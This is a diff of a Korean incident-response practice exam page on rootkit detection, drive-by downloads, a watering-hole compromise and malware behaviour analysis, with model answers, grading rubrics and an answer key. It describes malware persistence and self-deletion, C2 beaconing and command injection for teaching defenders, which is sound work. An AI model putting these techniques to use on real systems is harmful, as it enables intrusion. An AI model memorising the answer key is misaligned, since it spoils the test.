 # /mnt/ir/bin/busybox netstat -tanp | grep -c 203.0.113.200
@@ -438,29 +453,29 @@ cat: can't open '/etc/ld.so.preload': No such file or directory
 <rect x="540" y="10" width="170" height="40" rx="6" class="bx-cipher"/><text x="625" y="35" class="t-c t-b">시스템 도구</text>
 <rect x="10" y="62" width="180" height="40" rx="6" class="bx"/><text x="100" y="87" class="t-c t-sk">203.0.113.200:8443 연결</text>
 <rect x="10" y="114" width="180" height="40" rx="6" class="bx"/><text x="100" y="139" class="t-c t-sk">ld.so.preload 파일</text>
-<text x="280" y="88" class="t-c t-b">보임</text><text x="450" y="88" class="t-c t-bad">안 보임</text><text x="625" y="88" class="t-c t-bad">안 보임</text>
-<text x="280" y="140" class="t-c t-s">(볼 수 없음)</text><text x="450" y="140" class="t-c t-b">없음</text><text x="625" y="140" class="t-c t-s">(확인 안 함)</text>
+<text x="280" y="88" class="t-c t-b">보임</text><text x="450" y="88" class="t-c t-b">( ㉮ )</text><text x="625" y="88" class="t-c t-b">( ㉯ )</text>
+<text x="280" y="140" class="t-c t-s">(볼 수 없음)</text><text x="450" y="140" class="t-c t-b">( ㉰ )</text><text x="625" y="140" class="t-c t-s">(확인 안 함)</text>
 <path d="M10 108 L710 108" class="ln-thin"/>
 </svg>
-<figcaption><b>그림 K18-P2</b> db03에 대한 관점별 결과</figcaption>
+<figcaption><b>그림 K18-P2</b> db03에 대한 관점별 결과를 정리할 표. 빈칸은 (1)에서 위 명령 결과로 채운다.</figcaption>
 </figure>
-<p class="q-body">(1) 은닉이 일어난 층을 판단하고 근거를 쓰시오. (2) tainted 값 12288을 해석하시오. (3) 의심 모듈이 적재된 시각은 현재(14:20:31)로부터 대략 몇 시간 몇 분 전이며 몇 시 무렵인지 쓰시오(부팅 후 5시간 20분이 지났다). (4) 이 서버에 대해 이어서 할 조치를 순서대로 쓰시오.</p>
+<p class="q-body">(1) 그림 K18-P2의 빈칸 ㉮~㉰를 채우고, 은닉이 일어난 층을 판단해 근거를 쓰시오. (2) tainted 값 12288을 해석하시오. (3) 의심 모듈이 적재된 시각은 현재(14:20:31)로부터 대략 몇 시간 몇 분 전이며 몇 시 무렵인지 쓰시오(부팅 후 5시간 20분이 지났다). (4) 이 서버에 대해 이어서 할 조치를 순서대로 쓰시오.</p>
 <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
 <p><span class="ans-key">모범답안</span></p>
 <ul>
-<li>(1) 커널 층(적재형 커널 모듈, LKM). 근거: 외부 방화벽에는 연결이 보이는데 동적 링크와 무관한 정적 도구로도 보이지 않는다. ld.so.preload가 없어 라이브러리 선적재형은 아니다. 커널이 돌려주는 정보 자체가 조작된 것으로 본다. 또 서명 없는 트리 밖 모듈의 적재 기록이 있는데 현재 모듈 목록(/proc/modules)에는 그 이름이 없다.</li>
+<li>(1) ㉮ 안 보임(0건) ㉯ 안 보임(0건) ㉰ 파일 없음. 커널 층(적재형 커널 모듈, LKM). 근거: 외부 방화벽에는 연결이 보이는데 동적 링크와 무관한 정적 도구로도 보이지 않는다. ld.so.preload가 없어 라이브러리 선적재형은 아니다. 커널이 돌려주는 정보 자체가 조작된 것으로 본다. 또 서명 없는 트리 밖 모듈의 적재 기록이 있는데 현재 모듈 목록(/proc/modules)에는 그 이름이 없다.</li>
 <li>(2) 12288 = 8192(비트 13, 서명 검증을 통과하지 못한 모듈) + 4096(비트 12, 커널 소스 트리 밖에서 빌드된 모듈). 그런 모듈이 이번 부팅 이후 적재된 적이 있다는 뜻이며, 재부팅 전까지 지워지지 않는다.</li>
 <li>(3) 부팅 후 3601초(약 1시간 0분) 시점에 적재. 현재는 부팅 후 5시간 20분이므로 약 4시간 20분 전, 곧 10:00 무렵(부팅 시각 09:00 무렵 + 1시간).</li>
 <li>(4) ① 네트워크 격리(203.0.113.200 차단, 전원은 유지) → ② 메모리 덤프 확보(숨은 모듈·프로세스는 메모리에만 온전히 있다)와 해시 기록 → ③ 디스크 이미지 확보 → ④ 10:00 전후의 외부 로그(인증·접속·방화벽)로 침입 경로와 같은 지표의 다른 서버 확인 → ⑤ 깨끗한 매체로 재설치, 침입 경로 패치, 침입 이전 백업으로 데이터 복구 → ⑥ DB 계정·서버 계정 암호, SSH 키 등 모든 비밀값 교체 → ⑦ 강화 감시와 보고.</li>
 </ul>
-<p>채점 기준(16점): (1) 커널 층 판단 2.4점 + 근거 2.4점(정적 도구도 못 봄 1.6, 모듈 목록 불일치 0.8). (2) 3.2점(두 비트 각 1.6). (3) 3.2점(경과 시간 1.6 + 시각 1.6, ±5분 인정). (4) 4.8점(메모리를 전원 차단·재설치보다 먼저 1.6, 재설치 1.6, 비밀값 교체·범위 확인 1.6).</p>
+<p>채점 기준(16점): (1) 커널 층 판단 2.4점 + 근거 2.4점(정적 도구도 못 봄 1.6, 모듈 목록 불일치 0.8). 빈칸 ㉮~㉰는 근거 점수에 포함해 본다(㉮를 "보임"으로 채우고 커널 층이라 하면 근거 0점). (2) 3.2점(두 비트 각 1.6). (3) 3.2점(경과 시간 1.6 + 시각 1.6, ±5분 인정). (4) 4.8점(메모리를 전원 차단·재설치보다 먼저 1.6, 재설치 1.6, 비밀값 교체·범위 확인 1.6).</p>
 <p>해설: 지문에서 조회하는 동안 방화벽 세션 표에 연결이 살아 있었다고 했으므로 "조회한 순간 연결이 없어서 0건"일 가능성은 배제된다. 이 조건이 없다면 짧게 끝나는 연결은 먼저 조회 시점의 존재 여부부터 확인해야 한다. 교차 관점 비교(Cross-View Comparison)에서 "정적 도구에도 안 보이고 외부에서만 보인다"는 결과는 커널 모듈(LKM, Loadable Kernel Module) 루트킷의 전형적 모양이다. 이 경우 시스템 안의 어떤 도구도 믿을 수 없으므로 메모리 포렌식과 다른 매체로 부팅한 뒤의 디스크 분석이 필요하다. 전원을 먼저 끄면 커널 메모리에만 있는 모듈의 흔적과 진행 중인 연결 정보를 잃는다. 커널 메시지의 모듈 이름은 은닉된 뒤에도 남는 단서이므로 증거로 함께 보존한다.</p>
 </details>
 </section>
 
 <section class="q" id="q28">
-<div class="q-head"><span class="q-no">28</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">드라이브 바이 다운로드</span><span class="tag">난이도 상</span><span class="tag hot">빈출</span></div>
+<div class="q-head"><span class="q-no">28</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">PC 감염 분석</span><span class="tag">난이도 상</span><span class="tag hot">빈출</span></div>
 <p class="q-body">사내 PC 10.30.1.50의 사용자는 "여행 사이트에서 일정만 봤다"고 한다. 프록시 로그(Squid 기본 형식)와 PC의 Sysmon 기록이다. 1796878991은 2026-12-10 14:03:11 KST다. 물음에 답하시오.</p>
 <div class="q-box"><pre><code>[A] 프록시 로그
 ① 1796878991.020    210 10.30.1.50 TCP_MISS/200 35120 GET http://travel.example.com/ - HIER_DIRECT/203.0.113.61 text/html
@@ -480,18 +495,18 @@ cat: can't open '/etc/ld.so.preload': No such file or directory
 <details class="ans"><summary>모범답안과 해설</summary>
 <p><span class="ans-key">모범답안</span></p>
 <ul>
-<li>(1) 드라이브 바이 다운로드. 근거: ① 정상 사이트 방문 0.4초 뒤 사용자가 연 적 없는 도메인으로 302 리다이렉트, 이어 IP 주소 서버의 랜딩 페이지(Landing Page)와 이진 공격 코드가 자동으로 이어짐. ② ①부터 실행 파일 내려받기(⑤)까지 약 3.1초로 사람이 클릭할 시간이 아니다. ③ [B]에서 실행 파일의 부모가 탐색기가 아니라 브라우저(iexplore.exe)다. 브라우저의 실행 흐름이 취약점 공격으로 넘어갔다는 뜻이다. 덧붙여 ⑤는 이름이 .png인데 Content-Type이 실행 파일이다(확장자 위장).</li>
+<li>(1) 드라이브 바이 다운로드. 근거: ① 정상 사이트 방문 0.4초 뒤 사용자가 연 적 없는 도메인으로 302 리다이렉트, 이어 IP 주소 서버의 랜딩 페이지(Landing Page)와 이진 공격 코드가 자동으로 이어짐. ② ①부터 실행 파일 내려받기(⑤)까지 약 3초로 사람이 클릭할 시간이 아니다. ③ [B]에서 실행 파일의 부모가 탐색기가 아니라 브라우저(iexplore.exe)다. 브라우저의 실행 흐름이 취약점 공격으로 넘어갔다는 뜻이다. 덧붙여 ⑤는 이름이 .png인데 Content-Type이 실행 파일이다(확장자 위장).</li>
 <li>(2) 경유지: travel.example.com(203.0.113.61). 중간 리다이렉트: go.example.net(203.0.113.62). 유포지: 198.51.100.201. C&amp;C: upd-chk.example.org(198.51.100.202).</li>
-<li>(3) ①→⑤: 1796878994.112 − 1796878991.020 = 3.092초. 주기: ⑥→⑦ 301.588초, ⑦→⑧ 298.583초, 평균 약 300초(5분). [B]의 UtcTime 05:03:14는 KST 14:03:14로 ⑤(14:03:14.112) 직후다.</li>
+<li>(3) ①→⑤: 기록 시각(1열)끼리 빼면 1796878994.112 − 1796878991.020 = 3.092초. 시작 시각(1열 − 2열)으로 재면 ⑤ 1796878993.522 − ① 1796878990.810 = 2.712초. 주기: ⑥→⑦ 301.588초, ⑦→⑧ 298.583초, 평균 약 300초(5분). [B]의 UtcTime 05:03:14는 KST 14:03:14로 ⑤(14:03:14.112) 직후다.</li>
 <li>(4) 명령 예: <code>zcat -f /var/log/squid/access.log* | grep -E '198\.51\.100\.20[12]|go\.example\.net|upd-chk\.example\.org' | awk '{print $3, $7}' | sort | uniq -c</code>. 대응: 감염 PC 격리, 유포지·C&amp;C·중간 리다이렉트 주소 차단(프록시·DNS·방화벽), 메모리와 lgo1.exe 확보 후 분석·PC 재설치, 사용자 계정 암호 교체, 경유지 운영자에게 변조 통보, 브라우저·플러그인 패치와 지원 종료(EOL, End of Life) 브라우저 제거, 검색에서 찾은 PC를 감염(⑤·⑥ 있음)과 노출(③까지만)로 나눠 조치.</li>
 </ul>
-<p>채점 기준(16점): (1) 유형 1.6점 + 근거 3개 각 1.6점. (2) 주소 4개 각 0.8점. (3) ①→⑤ 1.6점 + 주기 1.6점. (4) 명령 1.6점(지표로 IP별 집계하면 인정) + 대응 1.6점(차단·격리·패치 중 둘 이상).</p>
-<p>해설: Squid 기본 로그에는 Referer가 없으므로 사이트 사이의 연결은 시각 간격과 순서로 잇는다. 경유지는 피해자이므로 차단 목록이 아니라 통보 대상이다. 정규식 <code>20[12]</code>는 201과 202를 함께 잡는다. 비콘(Beacon)의 주기가 일정하고 요청·응답 크기(48바이트)가 같다는 점이 자동 통신의 근거이며, 이 주기와 URL은 다른 PC 검색의 침해 지표(IoC, Indicator of Compromise)가 된다.</p>
+<p>채점 기준(16점): (1) 유형 1.6점 + 근거 3개 각 1.6점. (2) 주소 4개 각 0.8점. (3) ①→⑤ 1.6점(기록 시각 기준 3.092초와 시작 시각 기준 2.712초 모두 인정. 기준을 밝히지 않아도 둘 중 하나와 맞으면 인정) + 주기 1.6점. (4) 명령 1.6점(지표로 IP별 집계하면 인정) + 대응 1.6점(차단·격리·패치 중 둘 이상).</p>
+<p>해설: Squid 기본 로그에는 Referer가 없으므로 사이트 사이의 연결은 시각 간격과 순서로 잇는다. 줄 사이의 경과 시간은 개념편과 같이 1열(기록 시각)끼리 빼는 것을 기본으로 한다. 두 기준의 차이(0.38초)는 ①과 ⑤의 처리 시간 차이이고, 어느 쪽이든 "사람이 클릭할 시간이 아니다"라는 판단은 같다. 경유지는 피해자이므로 차단 목록(Denylist)이 아니라 통보 대상이다. 정규식 <code>20[12]</code>는 201과 202를 함께 잡는다. 비콘(Beacon)의 주기가 일정하고 요청·응답 크기(48바이트)가 같다는 점이 자동 통신의 근거이며, 이 주기와 URL은 다른 PC 검색의 침해 지표(IoC, Indicator of Compromise)가 된다.</p>
 </details>
 </section>
 
 <section class="q" id="q29">
-<div class="q-head"><span class="q-no">29</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">워터링 홀</span><span class="tag">난이도 상</span></div>
+<div class="q-head"><span class="q-no">29</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">표적 감염 분석</span><span class="tag">난이도 상</span></div>
 <p class="q-body">연구기관 A(출구 공인 IP 192.0.2.0/24)의 직원 세 명이 같은 날 감염되었다. 세 사람 모두 연구자 커뮤니티 포털(portal.example.org)을 방문했다. A 기관의 기록과 포털 운영자가 협조해 제공한 기록이다. 물음에 답하시오.</p>
 <div class="q-box"><pre><code>[A] A 기관 프록시 로그(일부, 세 사람 모두 같은 형태)
 1796…    131 10.40.2.11 TCP_MISS/200 48547 GET http://portal.example.org/assets/main.js - HIER_DIRECT/203.0.113.90 application/javascript
@@ -521,13 +536,13 @@ Dec  9 23:48:10 portal sshd[4122]: Accepted password for deploy from 203.0.113.1
 <li>(4) 포털 운영자: 삽입 코드 제거·배포본으로 복원, deploy 계정 암호 변경과 SSH 암호 인증 비활성화(공개키만 허용), 관리 접속 출발지 IP 제한, 다른 파일·계정 전수 점검, 정적 파일 무결성(Integrity) 점검 정례화, 회원 기관에 변조 기간 공지. A 기관: 감염 PC 격리·재설치, 198.51.100.150 차단, 같은 지표로 전 PC 검색, 브라우저·플러그인 패치, 침해사고 신고 기관·업계 채널에 지표 공유.</li>
 </ul>
 <p>채점 기준(16점): (1) 유형 1.6점 + 근거 3개 각 1.6점. (2) 시각 1.6점 + 경로(계정 탈취·SSH 암호 로그인) 1.6점 + 크기 대응 0.8점(프록시 바이트 수가 헤더를 포함한다는 점을 짚어야 함. "두 값이 같다"고만 쓰면 0점). (3) 선별 전달 2.4점. (4) 양쪽 각 2개, 개당 0.8점(합 3.2점).</p>
-<p>해설: 경유지 쪽 기록(파일 해시·수정 시각·인증 로그)은 "언제·어떻게 변조되었나"를, 표적 쪽 기록(프록시)은 "누가 감염되었나"를 알려 준다. 둘을 한 시간축에 놓아야 사건이 완성된다. 평소 공개키로만 들어오던 계정이 갑자기 암호(password)로, 처음 보는 IP에서 심야에 들어온 것이 계정 탈취의 정황이다. 웹 취약점이 없어도 관리 계정으로 정상 파일을 바꾸는 방식이 흔하다는 점을 놓치지 않는다.</p>
+<p>해설: 경유지 쪽 기록(파일 해시·수정 시각·인증 로그)은 "언제·어떻게 변조되었나"를, 표적 쪽 기록(프록시)은 "누가 감염되었나"를 알려 준다. 둘을 한 시간축에 놓아야 사건이 완성된다. 평소 공개키로만 들어오던 계정이 갑자기 암호(password)로, 처음 보는 IP에서 심야에 들어온 것이 계정 탈취의 정황이다(sshd 인증 로그 형식은 <a href="../concepts/k02-unix-ops.html#s12">K02 12절</a>, 인증 방식과 <code>sha256sum -c</code> 대조는 <a href="../concepts/k18-incident-scenarios.html#s6">개념편 6절</a>). 웹 취약점이 없어도 관리 계정으로 정상 파일을 바꾸는 방식이 흔하다는 점을 놓치지 않는다.</p>
 </details>
 </section>
 
 <section class="q" id="q30">
 <div class="q-head"><span class="q-no">30</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">행위 분석</span><span class="tag">난이도 중</span></div>
-<p class="q-body">메일로 들어온 invoice.exe를 격리된 분석 VM(관리자 권한 계정)에서 실행하고 다음 결과를 얻었다. 물음에 답하시오.</p>
+<p class="q-body">메일로 들어온 invoice.exe를 격리된 윈도우 10 분석 VM(관리자 권한 계정)에서 실행하고 다음 결과를 얻었다. 물음에 답하시오.</p>
 <div class="q-box"><pre><code>[A] 전후 비교
 Files added: 2
 C:\ProgramData\Intel\igfxsvc.exe
@@ -553,7 +568,7 @@ User-Agent: Mozilla/5.0 (Windows NT 6.1; WOW64; rv:45.0) Gecko/20100101 Firefox/
 <ul>
 <li>(1) 설치: 자신을 C:\ProgramData\Intel\igfxsvc.exe로 복사(그래픽 드라이버 관련 이름으로 위장). 지속성: 예약 작업 IntelGfxUpdate를 로그온 시(/sc onlogon) 가장 높은 권한(/rl highest)으로 실행되게 등록(/f 기존 작업 덮어쓰기). 은폐: ping으로 몇 초 기다린 뒤 원본 invoice.exe를 삭제(자기 삭제), 정상 제조사 이름을 흉내 낸 경로·작업 이름. 통신: api-sync.example.com(198.51.100.230)에 443번으로 접속해 감염 PC 식별자와 버전을 보내며 지시를 요청(/v2/poll).</li>
 <li>(2) 예: ① 파일 경로 C:\ProgramData\Intel\igfxsvc.exe(와 그 해시) ② 예약 작업 이름 IntelGfxUpdate ③ 도메인 api-sync.example.com ④ IP 198.51.100.230 ⑤ URL 경로 /v2/poll 또는 고정 User-Agent(윈도우 7 WOW64의 Firefox 45) ⑥ 행위: 메일 첨부 실행 파일이 schtasks로 onlogon·highest 작업을 만들고 자기 자신을 삭제.</li>
-<li>(3) ① 정상 드라이버 구성 요소가 설치되는 위치가 아닌 ProgramData 아래에 있고, 메일 첨부 파일이 만들어 낸 파일이다([B]에서 부모 프로세스가 invoice.exe). ② 설치 직후 원본을 지우고 외부 도메인으로 주기적 요청을 보내며, 사용자 에이전트가 실제 OS(분석 VM)와 맞지 않는 고정 문자열이다. 그 밖에 코드 서명(Code Signing)이 없거나 서명자가 제조사와 다른 점도 인정.</li>
+<li>(3) ① 정상 드라이버 구성 요소가 설치되는 위치가 아닌 ProgramData 아래에 있고, 메일 첨부 파일이 만들어 낸 파일이다([B]에서 부모 프로세스가 invoice.exe). ② 설치 직후 원본을 지우고 외부 도메인으로 주기적 요청을 보내며, 사용자 에이전트가 실제 OS(윈도우 10 분석 VM)와 맞지 않는 윈도우 7(Windows NT 6.1)의 고정 문자열이다. 그 밖에 코드 서명(Code Signing)이 없거나 서명자가 제조사와 다른 점도 인정.</li>
 </ul>
 <p>채점 기준(16점): (1) 네 항목 각 2.25점(9점). (2) 지문의 여섯 종류 중 서로 다른 종류의 지표 5개 각 1점(같은 종류 반복은 1개로 계산. 경로와 해시는 같은 "파일" 종류). (3) 근거 2개 각 1점.</p>
 <p>해설: 동적 분석(Dynamic Analysis)의 결과는 "설치 → 지속성 → 은폐 → 통신" 골격으로 정리하면 빠짐이 없다. 예약 작업은 C:\Windows\System32\Tasks 아래 같은 이름의 파일로도 남으므로 전후 비교에 보인다. <code>/tn</code>·<code>/tr</code>·<code>/sc</code>·<code>/rl</code>·<code>/f</code> 옵션의 뜻은 <a href="../concepts/k18-incident-scenarios.html#s7">개념편 7절</a>에 있다. 이름이 그럴듯해도 경로·부모 프로세스·서명으로 판단한다. 25번 해설처럼 고통의 피라미드로 묶으면 경로와 작업 이름은 둘 다 호스트 아티팩트 한 층이지만, 이 문제는 지문에서 "파일"과 "자동 실행 위치"를 다른 종류로 나눠 주었으므로 따로 센다. 지표는 해시만이 아니라 경로·작업 이름·도메인·IP·네트워크 아티팩트·행위를 섞어야 공격자가 파일을 다시 만들어도 탐지가 유지된다.</p>
@@ -567,14 +582,14 @@ User-Agent: Mozilla/5.0 (Windows NT 6.1; WOW64; rv:45.0) Gecko/20100101 Firefox/
 <table>
 <thead><tr><th class="c">번호</th><th>모범답안</th><th class="c">번호</th><th>모범답안</th></tr></thead>
 <tbody>
-<tr><td class="c">01</td><td>2026-12-08 04:05:12</td><td class="c">10</td><td>㉠ 기록 시각(유닉스 시각, 초) ㉡ 처리 시간(ms)</td></tr>
-<tr><td class="c">02</td><td>㉠ 로그인 UID 미설정 ㉡ 데몬(웹 서버)이 띄운 프로세스</td><td class="c">11</td><td>4D 5A ("MZ")</td></tr>
-<tr><td class="c">03</td><td>execve</td><td class="c">12</td><td>㉠ 경유지 ㉡ 유포지</td></tr>
+<tr><td class="c">01</td><td>2026-12-11 01:22:40</td><td class="c">10</td><td>㉠ 처리 시간(ms) ㉡ 1796905259.572</td></tr>
+<tr><td class="c">02</td><td>㉠ 로그인 UID 미설정(데몬이 띄움) ㉡ [나], auid=1001</td><td class="c">11</td><td>4D 5A ("MZ")</td></tr>
+<tr><td class="c">03</td><td>㉠ execve ㉡ -k ㉢ /etc/audit/rules.d/</td><td class="c">12</td><td>㉠ 크기 0 iframe으로 외부 주소 요청 ㉡ 업로드(i), siteop</td></tr>
 <tr><td class="c">04</td><td>㉠ | (파이프) ㉡ 명령 삽입</td><td class="c">13</td><td>워터링 홀</td></tr>
-<tr><td class="c">05</td><td>㉠ OUTPUT ㉡ --uid-owner</td><td class="c">14</td><td>1, 3, 22</td></tr>
+<tr><td class="c">05</td><td>㉠ ESTABLISHED,RELATED 허용 줄 누락 ㉡ LOG가 REJECT 뒤</td><td class="c">14</td><td>11, 13, 22</td></tr>
 <tr><td class="c">06</td><td>Egress 필터링</td><td class="c">15</td><td>UTF-16LE + Base64</td></tr>
-<tr><td class="c">07</td><td>㉠ /etc/ld.so.preload ㉡ 사용자 모드 루트킷</td><td class="c">16</td><td>120.5초</td></tr>
-<tr><td class="c">08</td><td>8192 + 4096 + 1</td><td class="c">17</td><td>비차단 연결 진행 중(실패 아님)</td></tr>
+<tr><td class="c">07</td><td>㉠ exe 링크가 /dev/shm/.k를 가리킴 ㉡ /etc/ld.so.preload</td><td class="c">16</td><td>120.5초</td></tr>
+<tr><td class="c">08</td><td>8192 + 4096 + 512 + 1</td><td class="c">17</td><td>㉠ filter_var(…, FILTER_VALIDATE_IP) 실패 시 중단 ㉡ escapeshellarg($ip)</td></tr>
 <tr><td class="c">09</td><td>12-07 01:13:30</td><td class="c">18</td><td>㉠ -F ㉡ -f</td></tr>
 </tbody>
 </table>
